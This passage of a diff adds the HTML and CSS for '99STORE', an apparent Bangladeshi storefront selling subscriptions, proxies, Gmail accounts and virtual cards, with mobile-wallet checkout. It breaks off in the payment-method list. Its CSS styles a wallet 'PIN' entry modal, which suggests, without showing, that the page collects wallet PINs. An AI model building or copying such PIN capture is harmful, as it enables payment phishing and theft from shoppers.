@@ -1,0 +1,618 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <meta name="theme-color" content="#009b4d" />
+  <title>99STORE — Premium Subscriptions</title>
+  <style>
+    :root{--green:#009b4d;--green-dark:#008a45;--green-soft:#eaf8f0;--ink:#111827;--muted:#64748b;--line:#e8edf0;--surface:#fff;--page:#fff;--shadow:0 5px 18px rgba(15,23,42,.055)}
+    *{box-sizing:border-box}html{scroll-behavior:smooth}body{margin:0;background:var(--page);color:var(--ink);font-family:Inter,ui-sans-serif,system-ui,-apple-system,"Segoe UI",Roboto,Arial,sans-serif;padding-bottom:88px}button,input,select,textarea{font:inherit}button{cursor:pointer}.wrap{width:min(1200px,100% - 36px);margin:auto}
+    .topbar{height:76px;background:#fff;border-bottom:1px solid #f0f2f3;position:sticky;top:0;z-index:30}.topbar-inner{height:100%;display:flex;align-items:center;justify-content:space-between;gap:18px}.left-tools,.right-tools{display:flex;align-items:center;gap:18px}.icon-btn{width:42px;height:42px;border:0;background:transparent;border-radius:12px;color:#18212b;display:grid;place-items:center;position:relative}.icon-btn:hover{background:#f1f8f4}.brand{display:flex;align-items:center;gap:9px;text-decoration:none;color:#111827;font-weight:900;font-size:26px;letter-spacing:-1.2px}.brand-mark{width:36px;height:36px;position:relative;display:inline-block}.brand-mark:before,.brand-mark:after{content:"";position:absolute;background:var(--green);transform:skewY(-28deg);border-radius:2px 7px 2px 2px}.brand-mark:before{width:12px;height:31px;left:3px;top:2px}.brand-mark:after{width:13px;height:24px;left:18px;top:6px;box-shadow:0 10px 0 -1px #20b86b}.round-user{width:44px;height:44px;border:0;border-radius:50%;background:#007d43;color:white;display:grid;place-items:center;box-shadow:0 4px 12px #009b4d35}.desktop-links{display:flex;align-items:center;gap:24px}.desktop-links a{color:#475569;text-decoration:none;font-size:14px;font-weight:650}.desktop-links a:hover{color:var(--green)}
+    .hero{margin:20px auto 0;min-height:248px;border-radius:28px;overflow:hidden;position:relative;background:radial-gradient(ellipse at 78% 35%,#087e56 0,#034b3a 35%,#002e27 75%);color:#fff;display:flex;align-items:center;padding:34px 7.5%;box-shadow:0 12px 30px rgba(0,90,55,.13)}.hero:before{content:"";position:absolute;width:520px;height:240px;border:1px solid #35d99a55;border-radius:50%;right:-60px;top:20px;transform:rotate(-18deg);box-shadow:0 0 0 24px #26d18a0c,0 0 0 52px #26d18a0a}.hero:after{content:"";position:absolute;width:380px;height:120px;border-top:2px solid #31e6a2aa;border-radius:50%;right:5%;bottom:15px;transform:rotate(-12deg);filter:blur(1px)}.hero-copy{position:relative;z-index:2;max-width:490px}.eyebrow{font-size:13px;font-weight:800;letter-spacing:.4px;color:#6df0b0;margin-bottom:7px}.hero h1{font-size:clamp(30px,5vw,48px);line-height:1.03;letter-spacing:-1.8px;margin:0 0 10px;font-weight:900}.hero h1 span{color:#46ed92}.hero p{margin:0;color:#d1f5e3;font-size:14px}.hero-cta{display:inline-flex;margin-top:20px;padding:11px 18px;border-radius:12px;background:#00a95a;color:#fff;text-decoration:none;font-size:13px;font-weight:800;box-shadow:0 7px 20px #00a95a40}.hero-art{position:absolute;right:7%;top:50%;transform:translateY(-50%);width:43%;height:190px;display:flex;align-items:center;justify-content:center;gap:12px;z-index:2}.app-tile{width:88px;height:104px;border-radius:20px;background:linear-gradient(145deg,#e6fff4,#70d9ad 45%,#087e57);border:2px solid #b6ffe0;box-shadow:0 15px 25px #001d18a8,inset 0 2px 8px #fff9;display:grid;place-items:center;color:#064b36;font-size:38px;font-weight:900;transform:rotate(-9deg)}.app-tile:nth-child(2){width:112px;height:130px;transform:translateY(-8px);background:linear-gradient(145deg,#f5fff9,#b6f4d5 45%,#07965b);font-size:23px}.app-tile:nth-child(3){transform:rotate(10deg);font-size:28px}.hero-dots{position:absolute;right:25px;bottom:17px;display:flex;gap:7px;z-index:3}.hero-dots i{width:8px;height:8px;border-radius:50%;background:#ffffff77}.hero-dots i:first-child{width:27px;border-radius:8px;background:white}
+    .section{margin-top:42px}.section-head{display:flex;align-items:center;justify-content:space-between;margin-bottom:18px;gap:12px}.section-title{font-size:27px;letter-spacing:-.7px;margin:0;font-weight:850;display:flex;align-items:center;gap:13px}.section-title:before{content:"";width:6px;height:31px;border-radius:5px;background:var(--green)}.view-all{color:#087a48;text-decoration:none;font-size:15px;font-weight:750;white-space:nowrap}.view-all span{font-size:22px;vertical-align:-2px;margin-left:5px}.product-rail{display:grid;grid-auto-flow:column;grid-auto-columns:minmax(235px,calc((100% - 36px)/3));gap:16px;overflow-x:auto;padding:2px 2px 14px;scroll-snap-type:x mandatory;scrollbar-width:none}.product-rail::-webkit-scrollbar{display:none}.product-card{scroll-snap-align:start;border:1px solid #e8edef;border-radius:23px;background:#fff;padding:12px;box-shadow:var(--shadow);min-width:0;transition:transform .2s,box-shadow .2s}.product-card:hover{transform:translateY(-3px);box-shadow:0 12px 26px #0f172a12}.product-art{height:145px;border-radius:16px;display:grid;place-items:center;position:relative;overflow:hidden;background:radial-gradient(circle at 50% 35%,#24b77d,#00573c 70%,#003b2b);color:#fff}.product-art:after{content:"";position:absolute;inset:auto -10% -38% -10%;height:65%;background:radial-gradient(ellipse,#baffdd77,transparent 68%);filter:blur(9px)}.product-logo{position:relative;z-index:1;width:78px;height:78px;border-radius:22px;background:linear-gradient(145deg,#fff,#d8f5e8);display:grid;place-items:center;color:#087b4b;font-size:36px;font-weight:950;box-shadow:0 10px 22px #001d1877,inset 0 1px 3px #fff;overflow:hidden;padding:8px}.product-name{font-size:18px;font-weight:750;margin:13px 0 9px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}.price{font-size:18px;font-weight:850;border-top:1px solid #f0f2f3;padding-top:12px}.card-actions{display:flex;gap:9px;margin-top:12px}.info-btn{width:47px;height:46px;border:1px solid #e5eaed;background:#fff;border-radius:14px;color:#536273;font-weight:900;font-size:18px}.buy-btn{flex:1;border:0;border-radius:14px;background:#008447;color:#fff;font-weight:800;box-shadow:0 5px 12px #00844725}.buy-btn:hover,.hero-cta:hover{background:#006f3c}.rail-dots{display:flex;justify-content:center;gap:9px;margin-top:8px}.rail-dots i{width:9px;height:9px;border-radius:50%;background:#d8dee4}.rail-dots i.active{width:31px;background:#009b4d;border-radius:9px}
+    .budget-grid{display:grid;grid-template-columns:repeat(2,1fr);gap:16px}.budget-card{border:1px solid #e6ebed;border-radius:24px;min-height:150px;padding:23px;display:flex;align-items:center;justify-content:space-between;position:relative;overflow:hidden;background:linear-gradient(110deg,#fff 55%,#effaf4);text-decoration:none;color:inherit}.budget-card:after{content:"";position:absolute;width:150px;height:150px;border-radius:50%;background:#dff6e9;right:-35px;bottom:-60px}.budget-info{position:relative;z-index:2}.budget-kicker{font-size:14px;color:#758191;font-weight:800;letter-spacing:1.5px}.budget-amount{font-size:38px;line-height:1.1;font-weight:950;letter-spacing:-1.5px}.budget-count{color:#087a48;font-size:15px;font-weight:800;margin-top:8px}.budget-emoji{font-size:50px;position:relative;z-index:2;filter:drop-shadow(0 8px 8px #087a4820);transform:rotate(9deg)}
+    .category-grid{display:grid;grid-template-columns:repeat(4,1fr);gap:13px}.category{border:1px solid var(--line);border-radius:17px;padding:17px 12px;text-align:center;text-decoration:none;color:var(--ink);background:#fff;box-shadow:0 3px 12px #0f172a05}.category .cat-icon{width:48px;height:48px;margin:0 auto 9px;border-radius:15px;background:var(--green-soft);display:grid;place-items:center;font-size:24px}.category strong{font-size:13px}.category:hover{border-color:#8ad7af;transform:translateY(-2px)}
+    .trust-strip{margin-top:44px;background:#f7fbf8;border:1px solid #edf3ef;border-radius:20px;padding:20px;display:grid;grid-template-columns:repeat(3,1fr);gap:15px}.trust-item{display:flex;gap:11px;align-items:center}.trust-icon{width:40px;height:40px;flex:none;border-radius:13px;background:#e2f7eb;color:#008447;display:grid;place-items:center;font-size:19px}.trust-item b{font-size:13px;display:block}.trust-item small{font-size:11px;color:#64748b}
+    footer{margin-top:42px;border-top:1px solid #edf0f2;padding:26px 0 34px;color:#64748b;font-size:12px}.footer-inner{display:flex;justify-content:space-between;gap:20px;flex-wrap:wrap}.footer-links{display:flex;gap:17px;flex-wrap:wrap}.footer-links a{color:#64748b;text-decoration:none}.bottom-nav{display:none;position:fixed;bottom:0;left:0;right:0;height:76px;background:#fff;border-top:1px solid #e9eef0;z-index:40;justify-content:space-around;align-items:center;padding:5px 8px calc(5px + env(safe-area-inset-bottom));box-shadow:0 -5px 18px #0f172a08}.nav-item{border:0;background:transparent;color:#738091;display:flex;flex-direction:column;align-items:center;gap:4px;font-size:11px;font-weight:650;min-width:54px}.nav-item svg{width:23px;height:23px}.nav-item.active{color:#087a48}.nav-item.search-main{width:66px;height:66px;border-radius:50%;background:#008447;color:#fff;margin-top:-34px;border:5px solid white;box-shadow:0 5px 16px #00844740}.nav-item.search-main svg{width:26px;height:26px}.toast{position:fixed;left:50%;bottom:95px;transform:translate(-50%,20px);opacity:0;pointer-events:none;background:#10251b;color:#fff;padding:12px 18px;border-radius:12px;font-size:13px;z-index:100;transition:.25s;box-shadow:0 8px 24px #0003;max-width:90%}.toast.show{opacity:1;transform:translate(-50%,0)}
+    .modal-backdrop{position:fixed;inset:0;background:#0b1712a6;z-index:70;display:none;align-items:center;justify-content:center;padding:18px;overflow-y:auto}.modal-backdrop.open{display:flex}.modal{width:min(420px,100%);background:#fff;border-radius:22px;padding:22px;box-shadow:0 20px 60px #0003;max-height:92vh;overflow-y:auto;margin:auto}.modal-head{display:flex;justify-content:space-between;align-items:center}.modal h3{margin:0;font-size:21px}.modal-close{border:0;background:#f1f5f3;border-radius:10px;width:34px;height:34px;font-size:20px;line-height:1}.modal p{color:#64748b;font-size:14px;line-height:1.55}.modal-price{font-weight:900;font-size:22px;margin:14px 0}.modal .buy-btn{width:100%;height:47px}
+    .cart-badge{position:absolute;top:1px;right:1px;background:#e11d48;color:#fff;font-size:10px;font-weight:800;min-width:18px;height:18px;border-radius:9px;display:none;place-items:center;padding:0 5px;border:2px solid #fff;line-height:1}
+    .cart-drawer-backdrop{position:fixed;inset:0;background:#0b171280;z-index:65;display:none}.cart-drawer-backdrop.open{display:block}
+    .cart-drawer{position:fixed;top:0;right:0;bottom:0;width:min(390px,100%);background:#fff;z-index:66;display:flex;flex-direction:column;transform:translateX(100%);transition:transform .3s;box-shadow:-10px 0 30px #0f172a18}.cart-drawer.open{transform:translateX(0)}
+    .cart-head{display:flex;justify-content:space-between;align-items:center;padding:18px 20px;border-bottom:1px solid #eef2f4}.cart-head h3{margin:0;font-size:18px}.cart-close{border:0;background:#f1f5f3;border-radius:10px;width:34px;height:34px;font-size:20px}
+    .cart-body{flex:1;overflow-y:auto;padding:8px 20px}.cart-item{display:flex;gap:12px;padding:14px 0;border-bottom:1px solid #f1f5f7;align-items:flex-start}.cart-item-logo{width:52px;height:52px;border-radius:12px;background:var(--green-soft);display:grid;place-items:center;flex:none;font-weight:900;color:#087a48;font-size:14px}.cart-item-info{flex:1;min-width:0}.cart-item-name{font-weight:700;font-size:14px;margin-bottom:3px;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}.cart-item-meta{font-size:12px;color:#64748b;margin-bottom:5px}.cart-item-qty{display:flex;align-items:center;gap:8px;margin-top:4px}.cart-item-qty button{width:26px;height:26px;border-radius:7px;border:1px solid #e2e8f0;background:#fff;font-weight:800;font-size:14px;line-height:1;display:grid;place-items:center;color:#334155}.cart-item-qty button:hover{background:#f1f8f4;border-color:#8ad7af}.cart-item-qty span{font-size:13px;font-weight:700;min-width:20px;text-align:center}.cart-item-price{font-weight:800;color:#087a48;font-size:14px;white-space:nowrap}.cart-item-remove{border:0;background:transparent;color:#94a3b8;font-size:18px;padding:0 4px;align-self:flex-start}.cart-item-remove:hover{color:#e11d48}
+    .cart-empty{text-align:center;color:#94a3b8;padding:50px 20px}.cart-empty-icon{font-size:52px;margin-bottom:12px;opacity:.5}
+    .cart-foot{padding:16px 20px;border-top:1px solid #eef2f4;background:#fafcfb}.cart-total{display:flex;justify-content:space-between;margin-bottom:12px;font-weight:700;font-size:14px}.cart-total b{color:#087a48;font-size:20px}.cart-checkout-btn{width:100%;height:48px;border:0;border-radius:13px;background:#008447;color:#fff;font-weight:800;font-size:15px}.cart-checkout-btn:hover{background:#006f3c}
+    .checkout-modal{width:min(500px,100%)}.checkout-steps{display:flex;gap:6px;margin:0 0 18px}.checkout-steps span{flex:1;height:4px;background:#e2e8f0;border-radius:2px;transition:.2s}.checkout-steps span.active{background:#008447}.checkout-view{animation:fadeIn .2s ease}@keyframes fadeIn{from{opacity:0;transform:translateY(4px)}to{opacity:1;transform:none}}.step-title{font-size:14px;font-weight:800;color:#111827;margin:0 0 12px}
+    .order-summary-box{border:1px solid #eef2f4;border-radius:14px;padding:14px;margin-bottom:16px;background:#fafcfb}.order-line{display:flex;justify-content:space-between;font-size:13px;padding:5px 0;gap:10px}.order-line .oname{overflow:hidden;text-overflow:ellipsis;white-space:nowrap}.order-line.total{border-top:1px solid #e2e8f0;margin-top:8px;padding-top:10px;font-weight:800;font-size:15px;color:#087a48}
+    .form-group{margin-bottom:12px}.form-group label{display:block;font-size:12px;font-weight:700;color:#475569;margin-bottom:6px}.form-group input{width:100%;height:44px;border:1px solid #e2e8f0;border-radius:11px;padding:0 13px;font-size:14px;background:#fff;outline:none;transition:.15s}.form-group input:focus{border-color:#009b4d;box-shadow:0 0 0 3px #009b4d18}.form-group input.error{border-color:#e11d48;background:#fff5f7}.form-row{display:grid;grid-template-columns:1fr 1fr;gap:10px}
+    .pay-methods{display:grid;grid-template-columns:repeat(2,1fr);gap:9px;margin:4px 0 14px}.pay-method{position:relative}.pay-method input{position:absolute;opacity:0;pointer-events:none}.pay-method label{display:flex;align-items:center;gap:8px;border:2px solid #e2e8f0;border-radius:12px;padding:11px 12px;cursor:pointer;font-size:13px;font-weight:700;transition:.15s;background:#fff}.pay-method input:checked + label{border-color:#009b4d;background:#eaf8f0;color:#087a48}.pay-method .pay-icon{font-size:18px;line-height:1}
+    .pay-fields{padding:14px;border-radius:12px;background:#f7fbf8;margin-bottom:14px;font-size:13px;color:#475569;line-height:1.5}.pay-fields .hint{font-size:12px;color:#64748b;margin:0}.card-row{display:grid;grid-template-columns:2fr 1fr;gap:8px;margin-top:8px}.card-row.three{grid-template-columns:1fr 1fr 1fr}
+    .pay-submit{width:100%;height:48px;border:0;border-radius:13px;background:#008447;color:#fff;font-weight:800;font-size:15px;margin-top:4px}.pay-submit:hover{background:#006f3c}.pay-submit:disabled{opacity:.6;cursor:not-allowed}.back-link{background:none;border:0;color:#64748b;font-size:13px;font-weight:600;padding:10px 0;margin-top:6px;display:block;width:100%;text-align:center}.back-link:hover{color:#087a48}
+    .success-screen{text-align:center;padding:8px 0}.success-icon{width:76px;height:76px;border-radius:50%;background:#eaf8f0;color:#008447;display:grid;place-items:center;font-size:42px;margin:0 auto 14px}.success-screen h3{margin:0 0 8px;font-size:20px}.success-screen p{color:#64748b;font-size:13px;margin:6px 0;line-height:1.5}.order-id{font-family:ui-monospace,Menlo,monospace;background:#f1f5f7;padding:8px 14px;border-radius:8px;display:inline-block;font-size:14px;margin:12px 0;font-weight:800;color:#087a48}.success-done{width:100%;height:46px;border:0;border-radius:13px;background:#008447;color:#fff;font-weight:800;margin-top:12px}.demo-badge{display:inline-block;background:#fef3c7;color:#92400e;font-size:10px;font-weight:800;padding:3px 8px;border-radius:6px;margin-left:8px;vertical-align:middle;letter-spacing:.3px}
+    .pin-backdrop{z-index:80}.pin-modal{width:min(360px,100%);padding:22px 20px 20px;text-align:center;border-radius:26px;position:relative;margin:auto}.pin-close{position:absolute;top:12px;right:12px;width:32px;height:32px;border:0;border-radius:10px;background:#f1f5f3;color:#475569;font-size:20px;line-height:1}.pin-header{display:flex;flex-direction:column;align-items:center;gap:2px;margin-bottom:14px}.pin-wallet-logo{font-size:38px;line-height:1;filter:drop-shadow(0 4px 6px #087a4825)}.pin-wallet-name{font-size:14px;font-weight:800;color:#087a48;margin-top:2px}.pin-amount{font-size:24px;font-weight:900;color:#111827;margin-top:4px;letter-spacing:-.5px}.pin-step-indicator{display:flex;justify-content:center;gap:6px;margin-bottom:14px}.pin-step-indicator i{width:28px;height:4px;border-radius:2px;background:#e2e8f0;transition:.2s}.pin-step-indicator i.active{background:#008447}.pin-title{font-size:16px;font-weight:800;margin-bottom:4px;color:#111827}.pin-subtitle{font-size:12px;color:#64748b;margin-bottom:14px;line-height:1.4}.pin-input-wrap{margin-bottom:8px}.pin-input-wrap input{width:100%;height:54px;border:2px solid #e2e8f0;border-radius:13px;padding:0 14px;font-size:16px;text-align:center;letter-spacing:2px;background:#fff;outline:none;transition:.15s;color:#111827}.pin-input-wrap input:focus{border-color:#009b4d;box-shadow:0 0 0 3px #009b4d1a}.pin-input-wrap input.error{border-color:#e11d48;background:#fff5f7;animation:shake .35s}@keyframes shake{0%,100%{transform:translateX(0)}20%,60%{transform:translateX(-6px)}40%,80%{transform:translateX(6px)}}.pin-error{color:#e11d48;font-size:12px;min-height:18px;margin:4px 0 8px;font-weight:600;text-align:center}.pin-submit{width:100%;height:48px;border:0;border-radius:13px;background:#008447;color:#fff;font-weight:800;font-size:15px}.pin-submit:hover{background:#006f3c}.pin-submit:disabled{opacity:.6;cursor:not-allowed}.pin-back-link{background:none;border:0;color:#64748b;font-size:12px;font-weight:600;padding:8px 0 0;display:block;width:100%;text-align:center}.pin-back-link:hover{color:#087a48}
+    .catalog-tools{display:flex;gap:10px;margin:0 0 16px;flex-wrap:wrap}.catalog-search{height:44px;display:flex;align-items:center;gap:9px;flex:1;min-width:190px;padding:0 13px;border:1px solid #e2e8f0;border-radius:13px;background:#fff;color:#64748b}.catalog-search span{font-size:24px;line-height:1}.catalog-search input{border:0;outline:0;min-width:0;flex:1;color:#111827;background:transparent;font-size:14px}.catalog-tools select{height:44px;min-width:155px;padding:0 12px;border:1px solid #e2e8f0;border-radius:13px;background:#fff;color:#334155;font-weight:650}.catalog-grid{display:grid;grid-template-columns:repeat(4,minmax(0,1fr));gap:14px}.catalog-grid .product-card{width:auto}.catalog-grid .product-art{height:138px}.brand-small{font-size:10px;font-weight:900;letter-spacing:.3px;color:#64748b;margin-top:2px}.empty-state{text-align:center;padding:28px;color:#64748b}.product-logo svg{width:100%;height:100%;display:block}.catalog-grid .product-name{font-size:15px;min-height:38px;white-space:normal;line-height:1.25}.product-card .price{color:#087a48}.product-card .price .fixed-price{font-size:19px}.product-card .price small{font-size:11px;color:#64748b;font-weight:600}.budget-card{cursor:pointer}
+    @media(max-width:900px){.catalog-grid{grid-template-columns:repeat(3,minmax(0,1fr))}}
+    @media(max-width:760px){body{padding-bottom:91px}.wrap{width:calc(100% - 28px)}.topbar{height:70px}.desktop-links{display:none}.hero{margin-top:14px;min-height:238px;padding:24px 7%;border-radius:24px}.hero-copy{max-width:60%}.hero h1{font-size:34px}.hero p{font-size:12px}.hero-art{right:2%;width:42%;gap:4px}.app-tile{width:55px;height:72px;border-radius:14px;font-size:25px}.app-tile:nth-child(2){width:75px;height:95px;font-size:17px}.app-tile:nth-child(3){font-size:20px}.section{margin-top:35px}.section-title{font-size:23px}.product-rail{grid-auto-columns:minmax(235px, 44%);gap:14px}.product-art{height:132px}.budget-grid{gap:12px}.budget-card{padding:16px;min-height:135px}.budget-amount{font-size:32px}.budget-emoji{font-size:39px}.category-grid{grid-template-columns:repeat(4,1fr);gap:8px}.category{padding:12px 5px}.category .cat-icon{width:42px;height:42px}.category strong{font-size:11px}.trust-strip{grid-template-columns:1fr;gap:13px;padding:16px}.bottom-nav{display:flex}.footer-inner{flex-direction:column}.round-user{width:42px;height:42px}}
+    @media(max-width:620px){.catalog-grid{grid-template-columns:repeat(2,minmax(0,1fr));gap:10px}.catalog-grid .product-card{padding:9px;border-radius:18px}.catalog-grid .product-art{height:112px}.catalog-grid .product-logo{width:66px;height:66px;border-radius:19px}.catalog-grid .product-name{font-size:14px;min-height:35px;margin:10px 0 7px}.catalog-grid .card-actions{gap:6px}.catalog-grid .info-btn{width:39px;height:42px}.catalog-grid .buy-btn{font-size:12px}.catalog-tools select{flex:1}.product-rail{grid-auto-columns:minmax(220px,78%)}}
+    @media(max-width:390px){.hero{min-height:220px}.hero h1{font-size:29px}.hero-art{opacity:.9;right:0}.product-rail{grid-auto-columns:78%}.section-title{font-size:21px}.budget-card{min-height:126px}.budget-amount{font-size:29px}.budget-emoji{font-size:32px}}
+  </style>
+</head>
+<body>
+  <header class="topbar">
+    <div class="wrap topbar-inner">
+      <div class="left-tools">
+        <button class="icon-btn" aria-label="Open menu" id="menuBtn"><svg width="25" height="25" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round"><path d="M3 6h18M3 12h18M3 18h18"/></svg></button>
+        <button class="icon-btn" aria-label="Shopping cart" id="cartBtn">
+          <svg width="25" height="25" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="9" cy="21" r="1"/><circle cx="20" cy="21" r="1"/><path d="M1 1h4l2.68 13.39a2 2 0 0 0 2 1.61h9.72a2 2 0 0 0 2-1.61L23 6H6"/></svg>
+          <span class="cart-badge" id="cartBadge">0</span>
+        </button>
+      </div>
+      <a class="brand" href="#home" aria-label="99STORE home"><span class="brand-mark"></span><span>99STORE</span></a>
+      <nav class="desktop-links"><a href="#home">Home</a><a href="#shop">Shop</a><a href="#categories">Categories</a><a href="#support">Support</a></nav>
+      <div class="right-tools"><button class="round-user" aria-label="Account" id="accountBtn"><svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><circle cx="12" cy="8" r="4"/><path d="M5 21a7 7 0 0 1 14 0"/></svg></button></div>
+    </div>
+  </header>
+  <main id="home" class="wrap">
+    <section class="hero" aria-label="Promotional banner">
+      <div class="hero-copy"><div class="eyebrow">99STORE</div><h1>AI &amp; Creative<br><span>Tools</span></h1><p>Premium subscriptions &amp; digital tools<br>Genuine access • Quick support</p><a class="hero-cta" href="#shop">Explore Products&nbsp; →</a></div>
+      <div class="hero-art" aria-hidden="true"><div class="app-tile">✦</div><div class="app-tile">Canva</div><div class="app-tile">Ps</div></div>
+      <div class="hero-dots"><i></i><i></i><i></i><i></i></div>
+    </section>
+    <section class="section" id="shop">
+      <div class="section-head"><h2 class="section-title">Popular Products</h2><a class="view-all" href="#categories">View all <span>›</span></a></div>
+      <div class="product-rail" id="productRail" aria-label="Popular products"></div>
+      <div class="rail-dots"><i class="active"></i><i></i><i></i><i></i><i></i></div>
+    </section>
+    <section class="section">
+      <div class="section-head"><h2 class="section-title">What's your budget?</h2></div>
+      <div class="budget-grid"><a class="budget-card" href="#shop" data-budget="99"><div class="budget-info"><div class="budget-kicker">UNDER</div><div class="budget-amount">৳99</div><div class="budget-count">33 products&nbsp; ›</div></div><div class="budget-emoji">📱✨</div></a><a class="budget-card" href="#shop" data-budget="199"><div class="budget-info"><div class="budget-kicker">UNDER</div><div class="budget-amount">৳199</div><div class="budget-count">33 products&nbsp; ›</div></div><div class="budget-emoji">💎📦</div></a></div>
+    </section>
+    <section class="section" id="categories">
+      <div class="section-head"><h2 class="section-title">Browse Categories</h2><a class="view-all" href="#shop">View all <span>›</span></a></div>
+      <div class="category-grid"><a class="category" href="#shop"><div class="cat-icon">🤖</div><strong>AI Tools</strong></a><a class="category" href="#shop"><div class="cat-icon">🎨</div><strong>Creative</strong></a><a class="category" href="#shop"><div class="cat-icon">🛡️</div><strong>VPN &amp; Security</strong></a><a class="category" href="#shop"><div class="cat-icon">🎬</div><strong>Streaming</strong></a><a class="category" href="#shop"><div class="cat-icon">🎵</div><strong>Music</strong></a><a class="category" href="#shop"><div class="cat-icon">💻</div><strong>Software</strong></a><a class="category" href="#shop"><div class="cat-icon">☁️</div><strong>Cloud Storage</strong></a><a class="category" href="#shop"><div class="cat-icon">📚</div><strong>Learning</strong></a></div>
+    </section>
+    <section class="section" id="all-products">
+      <div class="section-head"><h2 class="section-title">All Products</h2><span class="view-all" id="productCount">33 products</span></div>
+      <div class="catalog-tools"><label class="catalog-search"><span aria-hidden="true">⌕</span><input id="catalogSearch" type="search" placeholder="Search all products..." autocomplete="off"></label><select id="categoryFilter" aria-label="Filter by category"><option value="all">All categories</option><option value="premium-vpn">Premium VPN</option><option value="proxy">Proxy</option><option value="ai-tools-subscription">AI Tools & Subscription</option><option value="editing-tools">Editing Tools</option><option value="entertainment">Entertainment</option><option value="gmail-service">Gmail Service</option><option value="pc-software-tools">PC Software & Tools</option><option value="virtual-card">Virtual Card</option><option value="social-media">Social Media</option></select></div>
+      <div class="catalog-grid" id="catalogGrid"></div>
+      <p class="empty-state" id="emptyState" hidden>No matching products found.</p>
+    </section>
+    <section class="trust-strip" id="support"><div class="trust-item"><div class="trust-icon">✓</div><div><b>Verified checkout</b><small>Secure payment provider integration</small></div></div><div class="trust-item"><div class="trust-icon">⚡</div><div><b>Quick delivery</b><small>Delivery details shown before purchase</small></div></div><div class="trust-item"><div class="trust-icon">☏</div><div><b>Customer support</b><small>Help when you need it</small></div></div></section>
+  </main>
+  <footer><div class="wrap footer-inner"><div><strong style="color:#087a48">99STORE</strong><div style="margin-top:7px">Premium digital subscriptions &amp; tools.</div><div style="margin-top:8px">© 2026 99STORE. All rights reserved.</div></div><div class="footer-links"><a href="#home">Home</a><a href="#shop">Shop</a><a href="#support">Contact</a><a href="#support">Privacy</a><a href="#support">Terms</a></div></div></footer>
+  <nav class="bottom-nav" aria-label="Mobile navigation"><button class="nav-item active" data-nav="Home"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="m3 10 9-7 9 7v10a1 1 0 0 1-1 1h-5v-7H9v7H4a1 1 0 0 1-1-1z"/></svg>Home</button><button class="nav-item" data-nav="Shop"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M5 8h14l1 13H4L5 8Z"/><path d="M9 8V6a3 3 0 0 1 6 0v2"/></svg>Shop</button><button class="nav-item search-main" data-nav="Search" aria-label="Search"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg></button><button class="nav-item" data-nav="Wallet"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linejoin="round"><rect x="3" y="5" width="18" height="15" rx="2"/><path d="M3 8h18M16 14h2"/></svg>Wallet</button><button class="nav-item" data-nav="Account"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><circle cx="12" cy="8" r="4"/><path d="M5 21a7 7 0 0 1 14 0"/></svg>Account</button></nav>
+  <div class="toast" id="toast" role="status"></div>
+
+  <div class="modal-backdrop" id="modalBackdrop">
+    <div class="modal" role="dialog" aria-modal="true">
+      <div class="modal-head"><h3 id="modalTitle">Product details</h3><button class="modal-close" id="modalClose" aria-label="Close">×</button></div>
+      <p id="modalDesc"></p>
+      <div class="modal-price" id="modalPrice"></div>
+      <div style="display:flex;gap:9px">
+        <button class="info-btn" id="modalAddCart" style="width:auto;padding:0 16px;height:47px;font-size:13px;font-weight:800" title="Add to cart">🛒</button>
+        <button class="buy-btn" id="modalBuy" style="flex:1">Buy Now</button>
+      </div>
+    </div>
+  </div>
+
+  <div class="cart-drawer-backdrop" id="cartBackdrop"></div>
+  <aside class="cart-drawer" id="cartDrawer" aria-label="Shopping cart">
+    <div class="cart-head"><h3>Your Cart</h3><button class="cart-close" id="cartClose" aria-label="Close">×</button></div>
+    <div class="cart-body" id="cartBody"></div>
+    <div class="cart-foot">
+      <div class="cart-total"><span>Total</span><b id="cartTotal">৳0</b></div>
+      <button class="cart-checkout-btn" id="cartCheckoutBtn">Proceed to Checkout</button>
+    </div>
+  </aside>
+
+  <div class="modal-backdrop" id="checkoutBackdrop">
+    <div class="modal checkout-modal" role="dialog" aria-modal="true">
+      <div class="modal-head">
+        <h3 id="checkoutTitle">Checkout <span class="demo-badge" hidden>ACTIV</span></h3>
+        <button class="modal-close" id="checkoutClose" aria-label="Close">×</button>
+      </div>
+      <div class="checkout-steps" id="checkoutSteps"><span class="active"></span><span></span><span></span></div>
+
+      <div class="checkout-view" id="viewInfo">
+        <p class="step-title">1. Your Information</p>
+        <div class="form-group"><label>Full Name *</label><input id="cName" type="text" placeholder="Your name" autocomplete="name"></div>
+        <div class="form-row">
+          <div class="form-group"><label>Phone *</label><input id="cPhone" type="tel" placeholder="01XXXXXXXXX" autocomplete="tel"></div>
+          <div class="form-group"><label>Email</label><input id="cEmail" type="email" placeholder="you@email.com" autocomplete="email"></div>
+        </div>
+        <button class="pay-submit" id="toPayment">Continue to Payment →</button>
+      </div>
+
+      <div class="checkout-view" id="viewPayment" hidden>
+        <p class="step-title">2. Choose Payment Method</p>
+        <div class="pay-methods" id="payMethods">
+          <div class="pay-method"><input type="radio" name="payM" id="pm-bkash" value="bkash" checked><label for="pm-bkash"><span class="pay-icon">💗</span>bKash</label></div>
+          <div class="pay-method"><input type="radio" name="payM" id="pm-nagad" value="nagad"><label for="pm-nagad"><span class="pay-icon">🟠</span>Nagad</label></div>
+          <div class="pay-method"><input type="radio" name="payM" id="pm-rocket" value="rocket"><label for="pm-rocket"><span class="pay-icon">🚀</span>Rocket</label></div>
+          <div class="pay-method"><input type="radio" name="payM" id="pm-card" value="card"><label for="pm-card"><span class="pay-icon">💳</span>Card</label></div>
